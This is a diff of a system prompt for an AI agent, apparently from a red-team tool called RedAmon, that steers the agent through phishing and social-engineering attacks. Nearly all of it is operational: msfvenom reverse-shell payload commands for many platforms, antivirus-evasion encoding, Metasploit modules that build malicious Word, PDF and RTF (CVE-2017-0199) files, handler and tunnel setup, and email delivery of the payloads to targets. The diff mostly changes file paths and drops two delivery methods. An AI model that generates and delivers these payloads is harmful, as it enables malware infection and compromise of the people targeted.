@@ -16,8 +16,8 @@ PHISHING_SOCIAL_ENGINEERING_TOOLS = """
 **CRITICAL: This attack skill has been CLASSIFIED as phishing / social engineering.**
 **You MUST use the social engineering workflow below.**
 
-Focus on generating payloads, malicious documents, or web delivery mechanisms
-and delivering them to the target. Do NOT switch to other attack chain unless the user explicitly requests it.
+Focus on generating payloads or malicious documents and delivering them to the
+target. Do NOT switch to other attack chain unless the user explicitly requests it.
 
 ---
 
@@ -35,9 +35,9 @@ This unlocks `metasploit_console` and `kali_shell` (msfvenom) and ensures findin
 1. **Target platform**: Windows, Linux, macOS, Android, or multi-platform?
 2. **Delivery method**: Which approach?
    - **A) Standalone Payload** — executable/script the target runs directly (exe, elf, apk, py, ps1, bash)
-   - **B) Malicious Document** — weaponized Office/PDF/RTF/LNK file
-   - **C) Web Delivery** — one-liner command the target pastes (Python/PHP/PowerShell/Regsvr32)
-   - **D) HTA Delivery** — HTML Application served from attacker-hosted URL
+   - **B) Malicious Document** — weaponized Office (macro) / PDF file
+
+Only A and B are offered. **Web Delivery and HTA Delivery are NOT options here** (and are not listed above): each needs a SECOND inbound port (`SRVPORT`) for the target to download from, and your Kali sandbox exposes exactly ONE inbound port reachable from targets — your reverse handler port: the pool port, or `4444` reached through your tunnel (the exact value is in the "Pre-Configured Payload Settings" block above). The same rules out B4 (`office_word_hta`) and any module that opens an extra `SRVHOST`/`SRVPORT`. Prefer a standalone stageless payload (Method A), delivered through the chat download card or email; after you land a session you can upload further payloads over it.
 
 **If the objective already specifies the platform and method, skip asking and proceed.**
 
@@ -79,40 +79,44 @@ Run the handler with `-j` (background job) so it waits while you prepare and del
 Generate a payload binary/script using msfvenom:
 
 ```
-kali_shell: "msfvenom -p <payload> LHOST=<LHOST> LPORT=<LPORT> -f <format> -o /tmp/<output_filename>"
+kali_shell: "msfvenom -p <payload> LHOST=<LHOST> LPORT=<LPORT> -f <format> -o /workspace/<projectId>/notes/<output_filename>"
 ```
+
+`/workspace/<projectId>/` is your project workspace root (the exact path is under "Workspace Layout").
+Write every file the user will download under its `notes/`: the chat shows a download card only for a
+file of this project's workspace, never for one under `/tmp`.
 
 **Payload + Format Selection Matrix** (STAGELESS — works through any tunnel):
 
 **CRITICAL: CHECK "Pre-Configured Payload Settings" ABOVE. If ngrok or chisel is active, use the stageless payloads below. Staged variants FAIL through tunnels — sessions die in a loop.**
 
-| Target OS | Payload (stageless) | Format (`-f`) | Output File | Notes |
+| Target OS | Payload (stageless) | Format (`-f`) | Output File (under the workspace root) | Notes |
 |-----------|---------------------|---------------|-------------|-------|
-| Windows | `windows/meterpreter_reverse_tcp` | `exe` | `/tmp/payload.exe` | Most common |
-| Windows | `windows/meterpreter_reverse_https` | `exe` | `/tmp/payload.exe` | Encrypted, firewall bypass |
-| Windows | `windows/shell_reverse_tcp` | `exe` | `/tmp/shell.exe` | Shell fallback |
-| Windows | `windows/meterpreter_reverse_tcp` | `psh` / `psh-reflection` | `/tmp/payload.ps1` | PowerShell (fileless / AV evasion) |
-| Windows | `windows/meterpreter_reverse_tcp` | `vba` | `/tmp/payload.vba` | VBA macro (Office) |
-| Windows | `windows/meterpreter_reverse_tcp` | `hta-psh` | `/tmp/payload.hta` | HTA wrapping PS |
-| Linux | `linux/x64/meterpreter_reverse_tcp` | `elf` | `/tmp/payload.elf` | Standard Linux |
-| Linux | `linux/x64/shell_reverse_tcp` | `elf` | `/tmp/shell.elf` | Shell fallback |
-| Linux | `cmd/unix/reverse_bash` | `raw` | `/tmp/payload.sh` | Bash one-liner |
-| Linux | `cmd/unix/reverse_python` | `raw` | `/tmp/payload.py` | Python one-liner |
-| macOS | `osx/x64/meterpreter_reverse_tcp` | `macho` | `/tmp/payload.macho` | Mach-O |
-| Android | `android/meterpreter_reverse_tcp` | `raw` | `/tmp/payload.apk` | APK |
-| Java/Web | `java/meterpreter_reverse_tcp` | `war` | `/tmp/payload.war` | Tomcat/JBoss |
-| Multi | `python/meterpreter_reverse_tcp` | `raw` | `/tmp/payload.py` | Cross-platform |
+| Windows | `windows/meterpreter_reverse_tcp` | `exe` | `notes/payload.exe` | Most common |
+| Windows | `windows/meterpreter_reverse_https` | `exe` | `notes/payload.exe` | Encrypted, firewall bypass |
+| Windows | `windows/shell_reverse_tcp` | `exe` | `notes/shell.exe` | Shell fallback |
+| Windows | `windows/meterpreter_reverse_tcp` | `psh` / `psh-reflection` | `notes/payload.ps1` | PowerShell (fileless / AV evasion) |
+| Windows | `windows/meterpreter_reverse_tcp` | `vba` | `notes/payload.vba` | VBA macro (Office) |
+| Windows | `windows/meterpreter_reverse_tcp` | `hta-psh` | `notes/payload.hta` | HTA wrapping PS |
+| Linux | `linux/x64/meterpreter_reverse_tcp` | `elf` | `notes/payload.elf` | Standard Linux |
+| Linux | `linux/x64/shell_reverse_tcp` | `elf` | `notes/shell.elf` | Shell fallback |
+| Linux | `cmd/unix/reverse_bash` | `raw` | `notes/payload.sh` | Bash one-liner |
+| Linux | `cmd/unix/reverse_python` | `raw` | `notes/payload.py` | Python one-liner |
+| macOS | `osx/x64/meterpreter_reverse_tcp` | `macho` | `notes/payload.macho` | Mach-O |
+| Android | `android/meterpreter_reverse_tcp` | `raw` | `notes/payload.apk` | APK |
+| Java/Web | `java/meterpreter_reverse_tcp` | `war` | `notes/payload.war` | Tomcat/JBoss |
+| Multi | `python/meterpreter_reverse_tcp` | `raw` | `notes/payload.py` | Cross-platform |
 
 **Staged variant (direct connections only — NOT through tunnels):** replace the underscore with a slash to switch, e.g. `windows/meterpreter_reverse_tcp` → `windows/meterpreter/reverse_tcp`. The handler payload MUST EXACTLY MATCH the msfvenom payload — mixing staged/stageless = silent failure.
 
 **Encoding for AV evasion (optional):**
 ```
-msfvenom -p <payload> LHOST=<LHOST> LPORT=<LPORT> -e x86/shikata_ga_nai -i 5 -f exe -o /tmp/payload_encoded.exe
+msfvenom -p <payload> LHOST=<LHOST> LPORT=<LPORT> -e x86/shikata_ga_nai -i 5 -f exe -o /workspace/<projectId>/notes/payload_encoded.exe
 ```
 
 **After generation:** Verify the file was created:
 ```
-kali_shell: "ls -la /tmp/payload.exe && file /tmp/payload.exe"
+kali_shell: "ls -la /workspace/<projectId>/notes/payload.exe && hexdump -C /workspace/<projectId>/notes/payload.exe | head -2"
 ```
 
 ---
@@ -129,87 +133,37 @@ Staged payloads only work with direct connections (no tunnel).
 use exploit/multi/fileformat/office_word_macro; set PAYLOAD windows/meterpreter/reverse_tcp; set LHOST <LHOST>; set LPORT <LPORT>; set FILENAME malicious.docm; run
 ```
 
-**B2: Excel Document with VBA Macro**
-```
-use exploit/multi/fileformat/office_excel_macro; set PAYLOAD windows/meterpreter/reverse_tcp; set LHOST <LHOST>; set LPORT <LPORT>; set FILENAME malicious.xlsm; run
-```
-
 **B3: PDF Exploit (Adobe Reader)**
 ```
 use exploit/windows/fileformat/adobe_pdf_embedded_exe; set PAYLOAD windows/meterpreter/reverse_tcp; set LHOST <LHOST>; set LPORT <LPORT>; set FILENAME malicious.pdf; run
 ```
 
 **B4: RTF with HTA Handler (CVE-2017-0199)**
+**⚠ Needs a second inbound port — unavailable in your Kali sandbox.** `office_word_hta` opens an `SRVPORT` HTTP server that the target's RTF must reach to fetch the HTA; the sandbox exposes only the one reverse handler port, so the target can never reach `SRVPORT`. Use a self-contained document instead (B1 or B3 embed the payload directly), or Method A, and upload anything further over the session once you have one.
 ```
 use exploit/windows/fileformat/office_word_hta; set PAYLOAD windows/meterpreter/reverse_tcp; set LHOST <LHOST>; set LPORT <LPORT>; set SRVHOST 0.0.0.0; set SRVPORT 8080; set FILENAME malicious.rtf; run
 ```
 This module self-hosts the HTA payload — the RTF fetches it automatically when opened.
 
-**B5: LNK File (Malicious Shortcut)**
-```
-use exploit/windows/fileformat/lnk_shortcut_ftype_append; set PAYLOAD windows/meterpreter/reverse_tcp; set LHOST <LHOST>; set LPORT <LPORT>; set FILENAME malicious.lnk; run
-```
-
 **CRITICAL: Fileformat module output location:**
 All fileformat modules save output to `~/.msf4/local/<FILENAME>` of the user running msfconsole
-(`/root/.msf4/local/` only when it runs as root). Resolve the real path before copying:
+(`/root/.msf4/local/` only when it runs as root). Copy it, by the FILENAME you set, into the workspace:
 ```
-kali_shell: "F=$(ls -t ~/.msf4/local/ | head -1); cp ~/.msf4/local/$F /tmp/ && ls -la /tmp/$F"
+kali_shell: "cp ~/.msf4/local/<FILENAME> /workspace/<projectId>/notes/<FILENAME> && ls -la /workspace/<projectId>/notes/<FILENAME>"
 ```
 
 ---
 
-#### Method C: Web Delivery (Metasploit web_delivery via `metasploit_console`)
+#### Web Delivery and HTA Delivery — NOT AVAILABLE in your Kali sandbox
 
-Host a payload on a web server and generate a one-liner for the target to execute.
-
-**⚠ TUNNEL COMPATIBILITY:**
-Web delivery requires TWO open ports reachable by the target:
-1. **SRVPORT** (e.g. 8080) — HTTP server that serves the payload download
-2. **LPORT** (e.g. 4444) — reverse handler that catches the Meterpreter callback
-
-**→ If using ngrok (single tunnel): DO NOT use web_delivery.** ngrok only forwards ONE port (LPORT). Use Method A instead.
-**→ If using chisel tunnel: web delivery WORKS!** Chisel tunnels BOTH SRVPORT (8080) and LPORT (4444).
-   Set `SRVHOST 0.0.0.0` and `SRVPORT 8080`. The target downloads from `http://<VPS>:8080/...`.
-**→ If on the same LAN as the target: web delivery works** (both ports directly reachable).
-
-```
-use exploit/multi/script/web_delivery; set TARGET <target_number>; set PAYLOAD <payload>; set LHOST <LHOST>; set LPORT <LPORT>; set SRVHOST 0.0.0.0; set SRVPORT <srv_port>; run -j
-```
-
-**Target Selection:**
-
-| TARGET # | Language | One-liner runs on | Payload |
-|----------|----------|-------------------|---------|
-| 0 | Python | Linux/macOS/Win with Python | `python/meterpreter/reverse_tcp` |
-| 1 | PHP | Web server with PHP | `php/meterpreter/reverse_tcp` |
-| 2 | PSH (PowerShell) | Windows | `windows/meterpreter/reverse_tcp` |
-| 3 | Regsvr32 | Windows (AppLocker bypass) | `windows/meterpreter/reverse_tcp` |
-| 4 | pubprn | Windows (script bypass) | `windows/meterpreter/reverse_tcp` |
-| 5 | SyncAppvPublishingServer | Windows (bypass) | `windows/meterpreter/reverse_tcp` |
-| 6 | PSH (Binary) | Windows | `windows/meterpreter/reverse_tcp` |
-
-**After running:** The module prints a one-liner command. Copy this — it IS the delivery payload.
-The web_delivery server runs as a background job until the target executes the one-liner.
-
----
-
-#### Method D: HTA Delivery Server (`metasploit_console`)
-
-Host an HTA (HTML Application) that executes a payload when opened in a browser.
-
-**⚠ Same TUNNEL COMPATIBILITY as Method C:**
-HTA delivery also requires two reachable ports (SRVPORT for the HTA download + LPORT for the reverse callback).
-**→ If using ngrok (single tunnel): DO NOT use HTA delivery.** Use Method A instead.
-**→ If using chisel tunnel: HTA delivery WORKS!** Set `SRVHOST 0.0.0.0` and `SRVPORT 8080`.
-**→ If on the same LAN: HTA delivery works.**
-
-```
-use exploit/windows/misc/hta_server; set PAYLOAD windows/meterpreter/reverse_tcp; set LHOST <LHOST>; set LPORT <LPORT>; set SRVHOST 0.0.0.0; set SRVPORT 8080; run -j
-```
-
-**After running:** The module prints a URL like `http://<SRVHOST>:8080/random.hta`.
-The target must visit this URL or open the `.hta` file for the payload to execute.
+Metasploit's `web_delivery`, `hta_server` and `office_word_hta` each open a second
+inbound HTTP port (`SRVPORT`) that the target must reach to download the payload. Your
+sandbox exposes exactly ONE inbound port the target can reach — your reverse handler port
+(the pool port, or `4444` through your tunnel) — and neither the pool nor a tunnel
+forwards a second port. So the target can never reach `SRVPORT`, and these modules cannot
+produce a session here. Do NOT run them. Use **Method A** (a standalone stageless payload,
+delivered via the chat download card or email) or **Method B** (a self-contained
+document); after you land a session, `upload` any next stage over it.
 
 ---
 
@@ -217,25 +171,21 @@ The target must visit this URL or open the `.hta` file for the payload to execut
 
 **For msfvenom payloads (Method A):**
 ```
-kali_shell: "ls -la /tmp/<filename> && file /tmp/<filename>"
+kali_shell: "ls -la /workspace/<projectId>/notes/<filename> && hexdump -C /workspace/<projectId>/notes/<filename> | head -2"
 ```
 
 **For fileformat modules (Method B):**
 ```
-kali_shell: "ls -la /root/.msf4/local/ && cp /root/.msf4/local/<filename> /tmp/"
+kali_shell: "ls -la ~/.msf4/local/ && cp ~/.msf4/local/<filename> /workspace/<projectId>/notes/<filename>"
 ```
-
-**For web_delivery / HTA server (Method C & D):**
-Confirm the job is running: `jobs` in metasploit_console.
-Note the URL or one-liner printed in the output.
 
 ### Step 5: Deliver to Target
 
 #### Chat Download (default)
 Report the file location and details to the user.
-The file will be available for download directly in the chat interface:
-- File path: `/tmp/<filename>`
-- File size and type (from `ls -la` and `file` output)
+The file appears as a download card in the chat (only for a file of this project's workspace):
+- File path: `/workspace/<projectId>/notes/<filename>`
+- File size and type (from `ls -la` and the `hexdump` magic bytes)
 - Payload type and callback parameters (LHOST:LPORT)
 - Handler status (running in background)
 
@@ -243,9 +193,6 @@ The file will be available for download directly in the chat interface:
 Use `execute_code` with Python `smtplib` to send the payload/document as an email attachment or link.
 - If "Pre-Configured SMTP Settings" section exists above, use those settings directly.
 - If NO SMTP settings are configured, **MUST** ask user via `action="ask_user"` for: SMTP host, port, username, password, sender address, and target email. Do NOT attempt to send without credentials.
-
-#### Web Delivery Link (Method C & D)
-Report the one-liner command (Method C) or URL (Method D) to the user.
 
 ---
 
@@ -255,15 +202,12 @@ Report the one-liner command (Method C) or URL (Method D) to the user.
 |---------|-----|
 | msfvenom "Invalid payload" | Check payload name: `kali_shell: "msfvenom --list payloads \\| grep <term>"` |
 | Fileformat module "exploit completed but no session" | EXPECTED — fileformat modules generate files, not sessions. Session comes when target opens the file. |
-| Handler dies immediately | Check LHOST is correct. If using ngrok or chisel, set `ReverseListenerBindAddress 127.0.0.1` and `ReverseListenerBindPort <local tunnel port>` (the port your tunnel listens on = your LPORT, not necessarily 4444). |
-| Target executes but no callback | Check firewall/NAT. Try `reverse_https` or `bind_tcp` instead. If using ngrok or chisel, verify you are using a STAGELESS payload (underscore `_` not slash `/`). If using chisel, also check `/var/log/chisel.log` in kali-sandbox. |
+| Handler dies immediately | Check LHOST is correct, then follow the "Pre-Configured Payload Settings" block verbatim. WITH A TUNNEL (ngrok or chisel) do NOT bind on LPORT: the handler binds `ReverseListenerBindAddress 127.0.0.1` / `ReverseListenerBindPort 4444` (the local port the tunnel delivers to) while LPORT stays the PUBLIC tunnel port. WITH THE POOL (no tunnel) the handler and LPORT are both the assigned pool port — bind that. Never invent a port. |
+| Target executes but no callback | Check firewall/NAT. Try `reverse_https` or `bind_tcp` instead. If using ngrok or chisel, verify you are using a STAGELESS payload (underscore `_` not slash `/`). If using chisel, also check `/var/log/chisel.log` in your Kali sandbox. |
 | Session opens then dies instantly | You are using a STAGED payload through a tunnel (ngrok or chisel) — switch to STAGELESS (e.g. `meterpreter_reverse_tcp` not `meterpreter/reverse_tcp`). Staged payloads typically fail through TCP-forwarding tunnels (ngrok/chisel) but work over direct connections and full L3 tunnels (VPN). |
 | "Payload is too large" | Use staged payload (e.g., `reverse_tcp` not `reverse_tcp_rc4`) or different encoder. |
-| Web delivery one-liner blocked | Try different TARGET (Regsvr32=3 for AppLocker bypass). |
-| Web delivery: no session (ngrok) | Web delivery CANNOT work through ngrok (needs TWO ports). Switch to Method A or use chisel tunnel instead. |
-| Web delivery: no session (chisel) | Verify chisel is tunneling port 8080. Check `SRVHOST 0.0.0.0` and `SRVPORT 8080`. Verify the one-liner URL uses the VPS hostname. Check `/var/log/chisel.log`. |
-| HTA delivery: no session (ngrok) | Same as web delivery — HTA needs SRVPORT reachable. Use Method A or chisel. |
-| HTA delivery: no session (chisel) | Verify chisel tunnels port 8080. Check SRVHOST/SRVPORT settings and chisel logs. |
+| Web delivery: no session | Web delivery CANNOT work in your Kali sandbox at all: it needs a second inbound port (SRVPORT), and the sandbox exposes only the one reverse handler port whether you use the pool or a tunnel. The target can never reach SRVPORT. Switch to Method A (standalone stageless payload), or ask the user. |
+| HTA / office_word_hta: no session | Same as web delivery: these need SRVPORT reachable, which the sandbox's single inbound port cannot provide. Use a self-contained document or Method A, or ask the user. |
 | No session appears in RedAmon UI | You used `nc`/`netcat`/`socat` instead of Metasploit `exploit/multi/handler`. Kill the netcat listener and set up a proper handler via `metasploit_console`. Only Metasploit sessions are tracked by RedAmon. |
 | **Same approach fails 3+ times** | **STOP. Use action="ask_user" to discuss alternative approaches.** |
 """
@@ -284,7 +228,7 @@ Target OS?
 │   ├── User will run an executable? → -f exe (payload.exe)
 │   ├── Need fileless/AV evasion? → -f psh-reflection (payload.ps1)
 │   ├── Embedding in Office document? → -f vba (payload.vba) or use Method B
-│   ├── HTA delivery? → -f hta-psh (payload.hta) or use Method D
+│   ├── HTA delivery? → -f hta-psh (standalone payload.hta, delivered via the chat card — NOT a hosted hta_server, which needs a second inbound port the sandbox lacks)
 │   └── Java web app (Tomcat)? → -f war (payload.war)
 │
 ├── Linux
@@ -300,7 +244,7 @@ Target OS?
 │
 └── Unknown / Multi-platform
     ├── Python available? → -f raw with python/meterpreter (payload.py)
-    └── Web server? → -f war (payload.war) or web_delivery (Method C)
+    └── Web server? → -f war (payload.war) — NOT web_delivery (needs a second inbound port the sandbox lacks)
 ```
 
 ### msfvenom Quick Reference
